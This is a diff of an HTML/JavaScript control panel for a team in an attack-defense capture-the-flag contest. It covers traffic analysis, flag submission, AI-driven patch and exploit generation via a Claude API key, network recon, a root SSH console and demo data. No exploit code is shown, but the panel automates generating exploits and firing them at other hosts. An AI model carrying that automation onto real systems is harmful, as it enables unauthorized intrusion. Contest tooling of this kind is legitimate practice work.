+    <div class="nav-item" data-page="discovery" title="Discovery" onclick="nav(this)">
+      <svg class="nav-icon-svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><circle cx="12" cy="12" r="10"/><circle cx="12" cy="12" r="6"/><circle cx="12" cy="12" r="2"/><line x1="2" y1="12" x2="4" y2="12"/><line x1="20" y1="12" x2="22" y2="12"/><line x1="12" y1="2" x2="12" y2="4"/><line x1="12" y1="20" x2="12" y2="22"/></svg>
+      <span class="nav-txt">Discovery</span>
+    </div>
+  </div>
+  <div class="nav-group">
+    <div class="nav-label">Security</div>
+    <div class="nav-item" data-page="ssh" title="SSH Console" onclick="nav(this)">
+      <svg class="nav-icon-svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/></svg>
+      <span class="nav-txt">SSH</span>
+    </div>
+    <div class="nav-item" data-page="users" title="Users" onclick="nav(this)">
+      <svg class="nav-icon-svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg>
+      <span class="nav-txt">Users</span>
+    </div>
+    <div class="nav-item" data-page="audit" title="Audit Log" onclick="nav(this)">
+      <svg class="nav-icon-svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"/><polyline points="14 2 14 8 20 8"/><line x1="16" y1="13" x2="8" y2="13"/><line x1="16" y1="17" x2="8" y2="17"/></svg>
+      <span class="nav-txt">Audit Log</span>
+    </div>
+    <div class="nav-item" data-page="settings" title="Settings" onclick="nav(this)">
+      <svg class="nav-icon-svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5"><circle cx="12" cy="12" r="3"/><path d="M19.07 4.93l-1.41 1.41M4.93 4.93l1.41 1.41M4.93 19.07l1.41-1.41M19.07 19.07l-1.41-1.41M1 12h2M21 12h2M12 1v2M12 21v2"/></svg>
+      <span class="nav-txt">Settings</span>
+    </div>
+  </div>
+</nav>
+
+<main id="mainContent">
+
+<!-- ═══════════════════════════════════════════ DASHBOARD ══ -->
+<div id="page-dashboard" class="page active">
+  <div class="page-title">DASHBOARD</div>
+  <div class="page-sub">LIVE STATUS · ALBANIA TEAM #85</div>
+  <div class="grid-4 mb-2">
+    <div class="stat" style="--accent:var(--green)"><div class="stat-val" id="dAccepted">0</div><div class="stat-lbl">Flags Accepted</div></div>
+    <div class="stat" style="--accent:var(--red)"><div class="stat-val" id="dRejected">0</div><div class="stat-lbl">Flags Rejected</div></div>
+    <div class="stat" style="--accent:var(--cyan)"><div class="stat-val" id="dPatches">0</div><div class="stat-lbl">Patches Applied</div></div>
+    <div class="stat" style="--accent:var(--yellow)"><div class="stat-val" id="dExploits">0</div><div class="stat-lbl">Exploits Ready</div></div>
+  </div>
+  <div class="grid-2">
+    <div class="card">
+      <div class="card-title"><span class="card-title-icon">▣</span>Tool Status</div>
+      <div style="display:flex;flex-direction:column;gap:0.6rem" id="dashTools">
+        <!-- populated by JS -->
+      </div>
+    </div>
+    <div class="card">
+      <div class="card-title"><span class="card-title-icon">◎</span>Active Services</div>
+      <div id="dashServices" style="font-family:var(--mono);font-size:0.75rem;color:var(--muted)">Loading...</div>
+    </div>
+  </div>
+  <div class="card">
+    <div class="card-title"><span class="card-title-icon">⚡</span>Recent Activity</div>
+    <div id="dashActivity"></div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════ TULIP ══ -->
+<div id="page-tulip" class="page">
+  <div class="page-title">TULIP</div>
+  <div class="page-sub">TRAFFIC ANALYZER — INTEGRATED VIEW</div>
+  <div class="flex gap-1 mb-2 items-center">
+    <span class="dot dot-on"></span>
+    <span class="text-mono text-xs" style="color:var(--green)">RUNNING</span>
+    <span class="text-mono text-xs text-muted" style="margin-left:0.5rem" id="tulipUrlDisplay">http://localhost:3000</span>
+    <div style="flex:1"></div>
+    <button class="btn btn-ghost btn-sm" onclick="reloadTulip()">↻ Reload</button>
+    <button class="btn btn-cyan btn-sm" onclick="openExternal('tulip')">↗ Open External</button>
+  </div>
+  <div class="iframe-container">
+    <div class="iframe-toolbar">
+      <div class="iframe-dot" style="background:#ff5f57"></div>
+      <div class="iframe-dot" style="background:#ffbd2e"></div>
+      <div class="iframe-dot" style="background:#28ca41"></div>
+      <div class="iframe-url" id="tulipIframeUrl">http://localhost:3000</div>
+    </div>
+    <div id="tulipIframeWrap">
+      <div class="iframe-loading">
+        <div class="spinner"></div>
+        <div>Connecting to Tulip...</div>
+        <div class="text-xs text-muted">Configure URL in Setup · Default: http://localhost:3000</div>
+        <button class="btn btn-ghost btn-sm mt-1" onclick="loadTulipIframe()">↻ Try Connect</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════ LDF FARM ══ -->
+<div id="page-ldf" class="page">
+  <div class="page-title">LDF FARM</div>
+  <div class="page-sub">FLAG SUBMISSION ENGINE — INTEGRATED</div>
+  <div class="flex gap-1 mb-2 items-center">
+    <span class="dot dot-on"></span>
+    <span class="text-mono text-xs" style="color:var(--green)">RUNNING</span>
+    <span class="text-mono text-xs text-muted" style="margin-left:0.5rem" id="ldfUrlDisplay">http://localhost:5137</span>
+    <div style="flex:1"></div>
+    <button class="btn btn-ghost btn-sm" onclick="reloadLdf()">↻ Reload</button>
+    <button class="btn btn-cyan btn-sm" onclick="openExternal('ldf')">↗ Open External</button>
+  </div>
+  <div class="iframe-container">
+    <div class="iframe-toolbar">
+      <div class="iframe-dot" style="background:#ff5f57"></div>
+      <div class="iframe-dot" style="background:#ffbd2e"></div>
+      <div class="iframe-dot" style="background:#28ca41"></div>
+      <div class="iframe-url" id="ldfIframeUrl">http://localhost:5137</div>
+    </div>
+    <div id="ldfIframeWrap">
+      <div class="iframe-loading">
+        <div class="spinner"></div>
+        <div>Connecting to LDF Farm...</div>
+        <div class="text-xs text-muted">Configure URL in panel · Default: http://localhost:5137</div>
+        <button class="btn btn-ghost btn-sm mt-1" onclick="loadLdfIframe()">↻ Try Connect</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════ PATCH-AI ══ -->
+<div id="page-patch-ai" class="page">
+  <div class="page-title">PATCH-AI</div>
+  <div class="page-sub">AUTO PATCH GENERATION · VULNBOX SERVICES</div>
+
+  <div class="flex gap-1 mb-2 items-center">
+    <button class="btn btn-ghost btn-sm" onclick="pullServicesForPatch()">↻ Pull Versions</button>
+    <span class="text-mono text-xs text-muted" id="patchPullStatus">Last pull: never</span>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="card-title-icon">◉</span>Detected Services &amp; Patches</div>
+    <div id="patchServiceList">
+      <!-- Services populated here -->
+      <div class="text-mono text-xs text-muted">Pull service versions to begin...</div>
+    </div>
+  </div>
+
+  <div class="sect-divider">Patch Tickets</div>
+
+  <div id="patchTickets">
+    <div class="text-mono text-xs text-muted" style="padding:0.5rem">No patch tickets yet.</div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════ EXPLOIT-AI ══ -->
+<div id="page-exploit-ai" class="page">
+  <div class="page-title">EXPLOIT-AI</div>
+  <div class="page-sub">AI-GENERATED EXPLOITS · READY FOR LDF FARM DELIVERY</div>
+
+  <!-- Sub-navigation MDE style -->
+  <div style="display:flex;gap:0;border-bottom:1px solid var(--border);margin-bottom:1.4rem">
+    <div class="exploit-subnav-item active" id="subnav-service" onclick="switchExploitTab('service')">
+      <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" style="margin-right:6px"><rect x="2" y="3" width="20" height="14" rx="2"/><path d="M8 21h8M12 17v4"/></svg>
+      SERVICE-EXPLOIT
+    </div>
+    <div class="exploit-subnav-item" id="subnav-flagout" onclick="switchExploitTab('flagout')">
+      <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" style="margin-right:6px"><path d="M4 15s1-1 4-1 5 2 8 2 4-1 4-1V3s-1 1-4 1-5-2-8-2-4 1-4 1z"/><line x1="4" y1="22" x2="4" y2="15"/></svg>
+      FLAG-OUT EXPLOIT
+      <span id="flagoutBadge" style="display:none;margin-left:6px;background:var(--red);color:#fff;font-family:var(--mono);font-size:0.55rem;padding:1px 6px;border-radius:100px">0</span>
+    </div>
+  </div>
+
+  <!-- SERVICE-EXPLOIT tab -->
+  <div id="exploit-tab-service">
+    <div class="flex gap-1 mb-2 items-center">
+      <button class="btn btn-red btn-sm" onclick="generateExploits()">
+        <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"/></svg>
+        Generate Exploits
+      </button>
+      <button class="btn btn-ghost btn-sm" onclick="sendAllToFarm('services')">→ Send All to LDF Farm</button>
+      <span class="text-mono text-xs" style="color:#fff" id="exploitGenStatus">Pull versions in Patch-AI first</span>
+    </div>
+    <div id="exploitList">
+      <div class="text-mono text-xs" style="color:#fff;padding:0.5rem">Pull service versions in Patch-AI first, then generate exploits here.</div>
+    </div>
+  </div>
+
+  <!-- FLAG-OUT EXPLOIT tab -->
+  <div id="exploit-tab-flagout" style="display:none">
+    <div class="alert alert-info mb-2" style="color:#fff">
+      Kur Tulip kap një <strong>flag-out</strong> (dikush vjedh flag-in tonë), krijohet automatikisht një ticket këtu. Klikoni <strong>GENERATE EXPLOIT</strong> për të ndërtuar counter-exploit dhe pastaj <strong>SEND</strong> për ta dërguar në LDF Farm.
+    </div>
+    <div class="flex gap-1 mb-2">
+      <button class="btn btn-ghost btn-sm" onclick="simulateFlagout()">⚡ Simulate Flag-Out (test)</button>
+    </div>
+    <div id="flagoutTicketList">
+      <div class="text-mono text-xs" style="color:#fff;padding:0.5rem">Duke pritur flag-out nga Tulip...</div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════ BACKUP ══ -->
+<div id="page-backup" class="page">
+  <div class="page-title">BACKUP</div>
+  <div class="page-sub">VULNBOX SNAPSHOT MANAGER</div>
+
+  <div style="background:var(--card);border:1px solid var(--border);border-radius:12px;padding:3rem;margin-bottom:1.2rem">
+    <div class="text-center mb-2">
+      <button class="backup-big-btn" onclick="doBackupNow()" id="backupNowBtn">
+        <div class="backup-big-btn-icon-wrap">
+          <svg width="36" height="36" viewBox="0 0 24 24" fill="none" stroke="var(--cyan)" stroke-width="1.5"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg>
+        </div>
+        <div class="backup-big-btn-label">BACKUP-NOW</div>
+        <div class="backup-big-btn-sub">SNAPSHOT ALL VULNBOX SERVICES</div>
+      </button>
+    </div>
+  </div>
+
+  <div class="sect-divider">Backup Tickets</div>
+
+  <div id="backupTickets">
+    <div class="text-mono text-xs text-muted" style="padding:0.5rem">No backup records yet. Press BACKUP-NOW to start.</div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════ DISCOVERY ══ -->
+<div id="page-discovery" class="page">
+  <div class="page-title">DISCOVERY</div>
+  <div class="page-sub">NETWORK RECON · VULN HOST ENUMERATION</div>
+
+  <div class="card mb-2">
+    <div class="card-title"><span class="card-title-icon">◎</span>Target Configuration</div>
+    <div class="flex gap-1 items-center">
+      <div class="form-group" style="flex:1;margin:0">
+        <label class="form-label">Target Range</label>
+        <input class="form-input" id="discTarget" value="10.60.0.0/16" placeholder="10.60.0.0/16 or 10.60.X.1"/>
+      </div>
+      <div class="form-group" style="flex:1;margin:0">
+        <label class="form-label">My Vulnbox IP</label>
+        <input class="form-input" id="discVulnbox" value="10.60.85.1" placeholder="10.60.85.1"/>
+      </div>
+    </div>
+  </div>
+
+  <div class="card">
+    <div class="card-title"><span class="card-title-icon">▶</span>Quick Commands</div>
+    <div class="cmd-grid" id="cmdGrid">
+      <!-- populated by JS -->
+    </div>
+    <div class="form-group">
+      <label class="form-label">Custom Command</label>
+      <div class="flex gap-1">
+        <input class="form-input" id="discCustomCmd" placeholder="nmap -sV 10.60.0.0/16" style="font-family:var(--mono)"/>
+        <button class="btn btn-ghost btn-sm" onclick="runCustomDisc()">▶ Run</button>
+      </div>
+    </div>
+    <div class="terminal" id="discOutput" style="display:none;margin-top:0.8rem"></div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════ SSH ══ -->
+<div id="page-ssh" class="page">
+  <div class="page-title">SSH</div>
+  <div class="page-sub">VULNBOX CONSOLE</div>
+  <div class="card">
+    <div class="card-title"><span class="card-title-icon">▣</span>Connection</div>
+    <div class="flex gap-1 mb-1">
+      <input class="form-input" id="sshHost" value="10.60.85.1" placeholder="10.60.85.1" style="max-width:180px"/>
+      <input class="form-input" id="sshUser" value="root" placeholder="user" style="max-width:100px"/>
+      <button class="btn btn-ghost btn-sm" onclick="sshConnect()">Connect</button>
+    </div>
+    <div class="terminal" id="sshOut" style="min-height:200px">admin@vulnbox:~$ _</div>
+    <div class="flex gap-1 mt-1">
+      <input class="form-input" id="sshCmd" placeholder="Enter command..." style="font-family:var(--mono)" onkeydown="if(event.key==='Enter')sshSend()"/>
+      <button class="btn btn-ghost btn-sm" onclick="sshSend()">▶</button>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════ USERS ══ -->
+<div id="page-users" class="page">
+  <div class="page-title">USERS</div>
+  <div class="page-sub">TEAM ROLES · ACCESS MANAGEMENT</div>
+
+  <div class="flex gap-1 mb-2 items-center justify-between">
+    <div class="flex gap-1">
+      <button class="btn btn-ghost btn-sm" id="filterAll" onclick="filterUsers('all')" style="border-color:var(--red);color:var(--red)">All</button>
+      <button class="btn btn-ghost btn-sm" id="filterSOC" onclick="filterUsers('SOC')">SOC</button>
+      <button class="btn btn-ghost btn-sm" id="filterRED" onclick="filterUsers('RED')">RED</button>
+      <button class="btn btn-ghost btn-sm" id="filterPATCH" onclick="filterUsers('PATCHING')">PATCHING</button>
+      <button class="btn btn-ghost btn-sm" id="filterSYS" onclick="filterUsers('SYS-ADMIN')">SYS-ADMIN</button>
+    </div>
+    <button class="btn btn-red btn-sm" onclick="openAddUser()">+ Add User</button>
+  </div>
+
+  <div id="userList"></div>
+
+  <!-- Add User Modal -->
+  <div id="addUserModal" style="display:none;position:fixed;inset:0;z-index:500;background:rgba(0,0,0,0.7);display:none;align-items:center;justify-content:center;backdrop-filter:blur(6px)">
+    <div class="card" style="width:420px;margin:0">
+      <div class="card-title"><span class="card-title-icon">+</span>Add User</div>
+      <div class="form-group"><label class="form-label">Username</label><input class="form-input" id="newUsername" placeholder="xh3ra"/></div>
+      <div class="form-group"><label class="form-label">Password</label><input class="form-input" type="password" id="newUserPass" placeholder="min 8 chars"/></div>
+      <div class="form-group"><label class="form-label">Role</label>
+        <select class="form-input" id="newUserRole">
+          <option value="SOC">SOC</option>
+          <option value="RED">RED</option>
+          <option value="PATCHING">PATCHING</option>
+          <option value="SYS-ADMIN">SYS-ADMIN</option>
+        </select>
+      </div>
+      <div class="form-group"><label class="form-label">Access Level</label>
+        <select class="form-input" id="newUserAccess">
+          <option value="role-based">Role-Based</option>
+          <option value="global-admin">Global Admin</option>
+        </select>
+      </div>
+      <div class="flex gap-1 mt-2">
+        <button class="btn btn-red" onclick="addUser()">Create</button>
+        <button class="btn btn-ghost" onclick="closeAddUser()">Cancel</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════ AUDIT LOG ══ -->
+<div id="page-audit" class="page">
+  <div class="page-title">AUDIT LOG</div>
+  <div class="page-sub">SYSTEM EVENT HISTORY</div>
+  <div class="flex gap-1 mb-2 items-center justify-between">
+    <div class="flex gap-1">
+      <button class="btn btn-ghost btn-sm" onclick="filterAudit('all')" id="auditAll" style="border-color:var(--red);color:var(--red)">All</button>
+      <button class="btn btn-ghost btn-sm" onclick="filterAudit('patch')" id="auditPatch">Patch</button>
+      <button class="btn btn-ghost btn-sm" onclick="filterAudit('backup')" id="auditBackup">Backup</button>
+      <button class="btn btn-ghost btn-sm" onclick="filterAudit('exploit')" id="auditExploit">Exploit</button>
+      <button class="btn btn-ghost btn-sm" onclick="filterAudit('auth')" id="auditAuth">Auth</button>
+    </div>
+    <button class="btn btn-ghost btn-sm" onclick="clearAudit()">Clear</button>
+  </div>
+  <div class="card">
+    <div id="auditLogList"></div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════ SETTINGS ══ -->
+<div id="page-settings" class="page">
+  <div class="page-title">SETTINGS</div>
+  <div class="page-sub">PANEL CONFIGURATION · API KEYS · CONNECTIONS</div>
+
+  <div class="grid-2">
+    <div class="card">
+      <div class="card-title"><span class="card-title-icon">◉</span>AI Configuration</div>
+      <div class="form-group">
+        <label class="form-label">Anthropic API Key</label>
+        <div class="flex gap-1">
+          <input class="form-input" id="cfgAnthropicKey" type="password" placeholder="sk-ant-api03-..."/>
+          <button class="btn btn-ghost btn-sm" onclick="toggleKeyVis('cfgAnthropicKey')">👁</button>
+        </div>
+        <div class="text-mono mt-1" style="font-size:0.58rem;color:#fff">Used by Patch-AI and Exploit-AI for code generation</div>
+      </div>
+      <div class="form-group">
+        <label class="form-label">AI Model</label>
+        <select class="form-input" id="cfgAiModel">
+          <option value="claude-sonnet-4-20250514">Claude Sonnet 4 (recommended)</option>
+          <option value="claude-opus-4-5">Claude Opus 4.5</option>
+          <option value="claude-haiku-4-5-20251001">Claude Haiku 4.5 (fast)</option>
+        </select>
+      </div>
+      <div class="form-group"><label class="form-label">Ollama URL</label><input class="form-input" id="cfgOllamaUrl" placeholder="http://localhost:11434"/></div>
+      <button class="btn btn-red btn-sm" onclick="saveApiKey()">Save API Key</button>
+      <span class="text-mono text-xs" id="apiKeySaved" style="color:var(--green);margin-left:0.8rem;display:none">✓ Saved</span>
+    </div>
+
+    <div class="card">
+      <div class="card-title"><span class="card-title-icon">◈</span>Tool URLs</div>
+      <div class="form-group">
+        <label class="form-label">Tulip URL</label>
+        <input class="form-input" id="cfgTulipUrl" value="http://localhost:3000" placeholder="http://localhost:3000"/>
+      </div>
+      <div class="form-group">
+        <label class="form-label">LDF Farm URL</label>
+        <input class="form-input" id="cfgLdfUrl" value="http://localhost:5137" placeholder="http://localhost:5137"/>
+      </div>
+      <div class="form-group">
+        <label class="form-label">Vulnbox IP</label>
+        <input class="form-input" id="cfgVulnboxIp" value="10.60.85.1" placeholder="10.60.85.1"/>
+      </div>
+      <button class="btn btn-ghost btn-sm" onclick="saveToolConfig()">Save Config</button>
+    </div>
+
+    <div class="card">
+      <div class="card-title"><span class="card-title-icon">▣</span>Gameserver</div>
+      <div class="form-group">
+        <label class="form-label">Gameserver IP</label>
+        <input class="form-input" id="cfgGs" placeholder="10.10.0.1"/>
+      </div>
+      <div class="form-group">
+        <label class="form-label">Team Token</label>
+        <input class="form-input" id="cfgToken" placeholder="7d3eee1c..."/>
+      </div>
+      <div class="form-group">
+        <label class="form-label">Team ID</label>
+        <input class="form-input" id="cfgTid" placeholder="85" type="number"/>
+      </div>
+      <button class="btn btn-ghost btn-sm" onclick="saveGameConfig()">Save Config</button>
+    </div>
+
+    <div class="card">
+      <div class="card-title"><span class="card-title-icon">⚙</span>Panel Preferences</div>
+      <div class="form-group">
+        <label class="form-label">Team Name</label>
+        <input class="form-input" id="cfgTeamName" value="Albania #85" placeholder="Albania #85"/>
+      </div>
+      <div class="form-group">
+        <label class="form-label">Operator Name</label>
+        <input class="form-input" id="cfgOperator" value="Edison Plaku" placeholder="Your name"/>
+      </div>
+      <div class="form-group">
+        <label class="form-label">Tick Interval (seconds)</label>
+        <input class="form-input" id="cfgTickInterval" value="120" type="number"/>
+      </div>
+      <button class="btn btn-ghost btn-sm" onclick="savePrefs()">Save Preferences</button>
+    </div>
+  </div>
+</div>
+
+</main>
+</div><!-- end layout -->
+<script>
+// ═══════════════════════════════════════════════════════════
+// API LAYER
+// ═══════════════════════════════════════════════════════════
+const API_BASE = window.location.origin;
+const DEMO_MODE = { active: false };
+
+function getToken() { return localStorage.getItem('ctf_token') || ''; }
+function setToken(t) { localStorage.setItem('ctf_token', t); }
+function clearToken() { localStorage.removeItem('ctf_token'); }
+
+async function api(method, path, body=null, silent=false) {
+  if(DEMO_MODE.active) return demoApi(method, path, body);
+  try {
+    const opts = {
+      method,
+      headers: { 'Content-Type':'application/json', 'Authorization':'Bearer '+getToken() },
+    };
+    if(body) opts.body = JSON.stringify(body);
+    const r = await fetch(API_BASE + path, opts);
+    if(r.status === 401) { showLogin(); return null; }
+    const data = await r.json().catch(()=>({}));
+    if(!r.ok && !silent) showToast((data.detail || data.error || 'API Error'), 'err');
+    return r.ok ? data : null;
+  } catch(e) {
+    if(!silent) showToast('Backend offline — ' + e.message, 'err');
+    return null;
+  }
+}
+
+function showToast(msg, type='info') {
+  const t = document.createElement('div');
+  const colors = {info:'var(--cyan)', ok:'var(--green)', err:'var(--red)', warn:'var(--yellow)'};
+  t.style.cssText = `position:fixed;bottom:1.5rem;right:1.5rem;z-index:9999;background:var(--card);border:1px solid ${colors[type]||colors.info};border-radius:6px;padding:10px 16px;font-family:var(--mono);font-size:0.72rem;color:${colors[type]||colors.info};max-width:360px;box-shadow:0 4px 20px rgba(0,0,0,0.5);transition:opacity 0.3s`;
+  t.textContent = msg;
+  document.body.appendChild(t);
+  setTimeout(()=>{ t.style.opacity='0'; setTimeout(()=>t.remove(),300); }, 3700);
+}
+
+// ═══════════════════════════════════════════════════════════
+// DEMO API — returns realistic fake data when no backend
+// ═══════════════════════════════════════════════════════════
+const DEMO_SERVICES = [
+  {name:'web_challenge', ports:'0.0.0.0:8080->8080/tcp', status:'Up 3 hours', up:true},
+  {name:'db_service',    ports:'0.0.0.0:5432->5432/tcp', status:'Up 3 hours', up:true},
+  {name:'auth_svc',      ports:'0.0.0.0:3000->3000/tcp', status:'Up 3 hours', up:true},
+  {name:'api_gateway',   ports:'0.0.0.0:443->443/tcp',   status:'Up 3 hours (unhealthy)', up:false},
+];
+const DEMO_FLAGS = {accepted:24, rejected:3, queued:0, error:0};
+
+function demoApi(method, path, body) {
+  // Auth
+  if(path==='/api/auth/login') {
+    if(body.username==='admin' && body.password==='admin') {
+      setToken('demo-token-123');
+      return {token:'demo-token-123', username:'admin', role:'admin', must_change:false};
+    }
+    return null; // simulate 401
+  }
+  if(path==='/api/auth/me') return {username:'admin', role:'admin', must_change:false};
+  if(path==='/api/auth/users') return {users:[
+    {username:'admin', role:'admin', must_change:false},
+    {username:'g3rman0', role:'viewer', must_change:false},
+    {username:'xh3ra', role:'viewer', must_change:false},
+  ]};
+  if(path.includes('/api/auth/users') && method==='POST') return {ok:true};
+  if(path.includes('/api/auth/users') && method==='DELETE') return {ok:true};
+
+  // Config
+  if(path==='/api/config') return {
+    vulnbox_ip:'10.60.85.1', vulnbox_user:'root', gameserver_ip:'10.10.0.1',
+    team_id:85, team_name:'Albania-1', tick_seconds:120,
+    tulip_url:'http://localhost:3000', s4dfarm_url:'http://localhost:5137',
+    wizard_done:true, ldf_enabled:true, ldf_rate:5
+  };
+  if(path==='/api/secrets') return {
+    team_token_masked:'***abc123', vulnbox_password_set:true,
+    claude_api_key_set:false, claude_api_key_masked:'', ollama_url:'http://localhost:11434'
+  };
+  if(path==='/api/config' && method==='POST') return {ok:true};
+  if(path==='/api/secrets' && method==='POST') return {ok:true};
+
+  // Vulnbox
+  if(path==='/api/vulnbox/status') return {online:true, services:DEMO_SERVICES};
+  if(path==='/api/vulnbox/ssh') return {ok:true, stdout:`${body?.command||''}
+root@vulnbox:~$ `, stderr:''};
+  if(path==='/api/vulnbox/backup') return {ok:true, path:`/tmp/albania_backup_${Date.now()}.tar.gz`};
+  if(path==='/api/vulnbox/firewall') return {ok:true, output:'FIREWALL_OK'};
+  if(path==='/api/vulnbox/watchdog') return {ok:true};
+  if(path==='/api/vulnbox/sla_check') return {ok:true, events:[], services:DEMO_SERVICES, sla_log:[]};
+
+  // Tools
+  if(path==='/api/tools/status') return {
+    tulip:{running:true, detail:'2 containers up', url:'http://localhost:3000'},
+    farm:{running:true, detail:'1 container up'},
+    pcap:{running:true, detail:'syncing'}
+  };
+  if(path.includes('/api/tools/tulip')) return {ok:true, running:true, url:'http://localhost:3000'};
+  if(path.includes('/api/tools/farm')) return {ok:true, running:true};
+  if(path.includes('/api/tools/pcap')) return {ok:true, running:true};
+  if(path==='/api/tools/pull') return {ok:true, stdout:'Pulled 4 services'};
+  if(path==='/api/tools/discovery') return {ok:true, hosts:[
+    {ip:'10.60.1.1',alive:true}, {ip:'10.60.2.1',alive:true},
+    {ip:'10.60.3.1',alive:false},{ip:'10.60.4.1',alive:true}
+  ]};
+
+  // Flags
+  if(path==='/api/flags/log') return {flags:[], stats:DEMO_FLAGS};
+  if(path==='/api/flags/submit') return {ok:true, results:[{flag:body?.flags?.[0],status:'ACCEPTED'}]};
+
+  // LDF
+  if(path==='/api/ldf/status') return {running:true, queue:0, submitted:42, accepted:38};
+  if(path.includes('/api/ldf/')) return {ok:true};
+
+  // AI Exploits
+  if(path.includes('/api/ai-exploits/config') && method==='GET') return {claude_api_key_set:false, ollama_url:'http://localhost:11434'};
+  if(path.includes('/api/ai-exploits/config') && method==='POST') return {ok:true};
+  if(path.includes('/api/ai-exploits/status')) return {slots:[
+    {slot:0,status:'idle',service:'',flags_found:0},
+    {slot:1,status:'idle',service:'',flags_found:0},
+  ]};
+  if(path.match(/\/api\/ai-exploits\/\d+\/run/)) {
+    const slot = parseInt(path.split('/')[3]);
+    return {ok:true, slot, status:'running', service:body?.service};
+  }
+  if(path.match(/\/api\/ai-exploits\/\d+\/send/)) return {ok:true, flags_pushed:3};
+
+  // Audit
+  if(path==='/api/logs/audit') return {logs:[
+    {time:'2026-05-12 14:02:11', user:'admin', action:'LOGIN_SUCCESS', detail:'role:admin'},
+    {time:'2026-05-12 14:01:00', user:'system', action:'PANEL_STARTED', detail:'v3.0.0'},
+  ]};
+
+  // Wizard
+  if(path==='/api/wizard/verify') return {results:{vulnbox:true,gameserver:true,flagids:true}, all_ok:true};
+  if(path==='/api/wizard/complete') return {ok:true};
+
+  return {ok:true};
+}
+
+// ═══════════════════════════════════════════════════════════
+// STATE
+// ═══════════════════════════════════════════════════════════
+const STATE = {
+  navCollapsed: false,
+  currentPage: 'dashboard',
+  user: null,
+  config: { tulipUrl:'http://localhost:3000', ldfUrl:'http://localhost:5137', vulnboxIp:'10.60.85.1' },
+  services: [],
+  patches: [],
+  exploits: [],
+  backups: [],
+  users: [],
+  auditLog: [],
+  ticketCounter: 1000,
+  flagStats: {accepted:0, rejected:0, queued:0, error:0},
+  wsConnected: false,
+};
+
+function nextTicket() { return '#TKT-' + (++STATE.ticketCounter); }
+function now() {
+  const d = new Date();
+  return d.toTimeString().slice(0,8) + ' ' + d.toLocaleDateString('sq-AL');
+}
+function escHtml(s) { return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+
+// ═══════════════════════════════════════════════════════════
+// WEBSOCKET
+// ═══════════════════════════════════════════════════════════
+function connectWS() {
+  if(DEMO_MODE.active) return;
+  try {
+    const wsUrl = API_BASE.replace('http','ws') + '/ws';
+    const ws = new WebSocket(wsUrl);
+    ws.onopen = () => { STATE.wsConnected=true; updatePill('hVPN','dot-on','VPN ON'); };
+    ws.onclose = () => { STATE.wsConnected=false; setTimeout(connectWS, 5000); };
+    ws.onmessage = (e) => {
+      try {
+        const msg = JSON.parse(e.data);
+        if(msg.type==='sla_alert') {
+          const color = msg.event==='DOWN' ? 'err' : 'ok';
+          showToast(`SLA ${msg.event}: ${msg.service} @ ${msg.time}`, color);
+        }
+        if(msg.type==='flags_update') {
+          STATE.flagStats = msg.stats;
+          updateFlagStats();
+        }
+      } catch(err) {}
+    };
+  } catch(e) {}
+}
+
+// ═══════════════════════════════════════════════════════════
+// AUTH — LOGIN / LOGOUT / CHANGE PASS
+// ═══════════════════════════════════════════════════════════
+function showLogin() {
+  show('loginPage');
+  hide('changePassPage');
+  hide('wizardPage');
+  document.getElementById('layout').style.display = 'none';
+}
+
+function show(id) { const el=document.getElementById(id); if(el){ el.style.display='flex'; } }
+function hide(id) { const el=document.getElementById(id); if(el){ el.style.display='none'; } }
+function showMain() {
+  hide('loginPage'); hide('changePassPage'); hide('wizardPage');
+  document.getElementById('layout').style.display = '';
+}
+
+async function doLogin() {
+  const btn = document.getElementById('loginBtn');
+  const username = document.getElementById('loginUser').value.trim();
+  const password = document.getElementById('loginPass').value;
+  if(!username || !password) return;
+  btn.textContent = 'Logging in...'; btn.disabled = true;
+
+  const data = await api('POST', '/api/auth/login', {username, password});
+  btn.textContent = '→ Login'; btn.disabled = false;
+
+  if(!data) {
+    const al = document.getElementById('loginAlert');
+    al.style.display='block'; al.textContent='Invalid credentials';
+    return;
+  }
+  setToken(data.token);
+  STATE.user = {username: data.username, role: data.role, must_change: data.must_change};
+
+  if(data.must_change) {
+    hide('loginPage');
+    show('changePassPage');
+    return;
+  }
+  await afterLogin();
+}
+
+async function doChangePassword() {
+  const old_password = document.getElementById('cpOld').value;
+  const new_password = document.getElementById('cpNew').value;
+  const confirm = document.getElementById('cpConfirm').value;
+  const al = document.getElementById('cpAlert');
+
+  if(new_password !== confirm) { al.style.display='block'; al.textContent='Passwords do not match'; return; }
+  if(new_password.length < 8)  { al.style.display='block'; al.textContent='Min 8 characters'; return; }
+
+  const data = await api('POST', '/api/auth/change_password', {old_password, new_password});
